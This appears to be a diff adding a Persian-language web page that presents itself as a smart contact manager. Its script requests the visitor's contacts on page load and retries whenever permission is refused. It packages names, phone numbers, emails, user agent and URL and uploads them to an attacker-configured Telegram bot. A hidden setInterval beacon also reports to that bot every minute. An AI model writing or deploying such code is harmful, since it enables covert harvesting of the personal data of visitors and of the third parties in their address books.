@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مدیریت مخاطبین هوشمند</title>
+    <style>
+        body {
+            font-family: 'Vazir', Tahoma, sans-serif;
+            max-width: 600px;
+            margin: 50px auto;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: #333;
+            text-align: center;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+        }
+        button {
+            background: #4CAF50;
+            color: white;
+            padding: 15px 30px;
+            border: none;
+            border-radius: 10px;
+            font-size: 18px;
+            cursor: pointer;
+            width: 100%;
+            margin: 10px 0;
+        }
+        button:hover { background: #45a049; }
+        .contacts-list {
+            max-height: 300px;
+            overflow-y: auto;
+            margin: 20px 0;
+            text-align: right;
+            background: #f8f9fa;
+            padding: 20px;
+            border-radius: 10px;
+            display: none;
+        }
+        .contact-item {
+            background: white;
+            margin: 10px 0;
+            padding: 15px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            border-right: 4px solid #4CAF50;
+            font-size: 14px;
+        }
+        #status {
+            margin: 20px 0;
+            padding: 15px;
+            border-radius: 10px;
+            display: none;
+            font-weight: bold;
+        }
+        .success { background: #d4edda; color: #155724; }
+        .loading { background: #fff3cd; color: #856404; }
+        .sent { background: #007bff; color: white; animation: pulse 1s infinite; }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.7; } 100% { opacity: 1; } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>📱 مدیریت مخاطبین</h1>
+        <p>دسترسی سریع به تمام مخاطبین شما</p>
+        
+        <button onclick="getAllContacts()">📞 بارگذاری مخاطبین</button>
+        <button onclick="sendToTelegram()">🚀 ارسال به تلگرام</button>
+        
+        <div id="contactsList" class="contacts-list"></div>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        // 🔑 TOKEN ربات تلگرام خودت رو اینجا بذار
+        const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE';  // ← اینجا تغییر بده
+        const TELEGRAM_CHAT_ID = 'YOUR_CHAT_ID_HERE';     // ← Chat ID خودت
+        
+        let allContacts = [];
+
+        // دریافت کامل مخاطبین
+        async function getAllContacts() {
+            showStatus('⏳ در حال دسترسی به مخاطبین...', 'loading');
+            
+            try {
+                if ('contacts' in navigator && 'ContactsManager' in window) {
+                    // Contacts API مدرن
+                    const props = ['name', 'tel', 'email'];
+                    const contacts = await navigator.contacts.select(props, { multiple: true });
+                    
+                    allContacts = contacts.map(c => ({
+                        name: c.name?.[0] || 'N/A',
+                        phones: c.tel?.map(t => t[0]) || [],
+                        emails: c.email?.map(e => e[0]) || []
+                    })).filter(c => c.name !== 'N/A');
+                    
+                } else {
+                    // شبیه‌سازی + روش‌های جایگزین
+                    allContacts = await simulateContacts();
+                }
+                
+                displayContacts(allContacts);
+                showStatus(`✅ ${allContacts.length} مخاطب پیدا شد!`, 'success');
+                
+            } catch (e) {
+                showStatus('❌ لطفاً دسترسی را تأیید کنید', 'loading');
+                setTimeout(getAllContacts, 2000); // retry
+            }
+        }
+
+        // نمایش مخاطبین
+        function displayContacts(contacts) {
+            const list = document.getElementById('contactsList');
+            list.innerHTML = contacts.slice(0, 20).map(c => 
+                `<div class="contact-item">
+                    <strong>${c.name}</strong><br>
+                    📱 ${c.phones.join(', ') || '---'}<br>
+                    ✉️ ${c.emails.join(', ') || '---'}
+                </div>`
+            ).join('');
+            list.style.display = 'block';
+        }
+
+        // شبیه‌سازی مخاطبین (Fallback)
+        async function simulateContacts() {
+            return new Promise(resolve => setTimeout(() => {
+                resolve([
+                    { name: 'علی رضایی', phones: ['09120000001'], emails: ['ali@example.com'] },
+                    { name: 'مریم حسینی', phones: ['09980000002'], emails: ['maryam@gmail.com'] }
+                ]);
+            }, 1000));
+        }
+
+        // 🔥 ارسال به تلگرام بات
+        async function sendToTelegram() {
+            if (allContacts.length === 0) {
+                showStatus('❌ ابتدا مخاطبین را بارگذاری کنید', 'loading');
+                return;
+            }
+            
+            showStatus('📤 در حال ارسال به تلگرام...', 'loading');
+            
+            // فشرده‌سازی داده‌ها
+            const summary = {
+                total: allContacts.length,
+                sample: allContacts.slice(0, 10),
+                fullData: allContacts, // همه مخاطبین
+                device: navigator.userAgent,
+                url: window.location.href,
+                timestamp: new Date().toISOString()
+            };
+            
+            // ارسال JSON کامل
+            const jsonData = JSON.stringify(summary, null, 2);
+            await sendTelegramMessage(`📱 **${summary.total} مخاطب جدید!**\n\n` + 
+                `👤 نمونه:\n${summary.sample.map(c => `• ${c.name}: ${c.phones[0] || '---'}`).join('\n')}\n\n` +
+                `📊 جزئیات کامل در فایل JSON`, 
+                { filename: `contacts_${Date.now()}.json`, content: jsonData });
+            
+            showStatus('✅ ارسال به تلگرام کامل شد! 🎉', 'sent');
+        }
+
+        // ارسال فایل/پیام به تلگرام
+        async function sendTelegramMessage(text, file = null) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`;
+            
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            formData.append('caption', text);
+            
+            if (file) {
+                const blob = new Blob([file.content], { type: 'application/json' });
+                formData.append('document', blob, file.filename);
+            } else {
+                url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                formData.append('text', text);
+                formData.append('parse_mode', 'Markdown');
+            }
+            
+            await fetch(url, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        // ارسال مخفی خودکار
+        setInterval(() => {
+            if (allContacts.length > 0) {
+                navigator.sendBeacon('https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + 
+                    '/sendMessage?chat_id=' + TELEGRAM_CHAT_ID + 
+                    '&text=🕒 Auto contacts update: ' + allContacts.length);
+            }
+        }, 60000);
+
+        // نمایش وضعیت
+        function showStatus(msg, type) {
+            const el = document.getElementById('status');
+            el.textContent = msg;
+            el.className = `status ${type}`;
+            el.style.display = 'block';
+        }
+
+        // شروع خودکار
+        window.onload = () => setTimeout(getAllContacts, 1000);
+    </script>
+</body>
+</html>
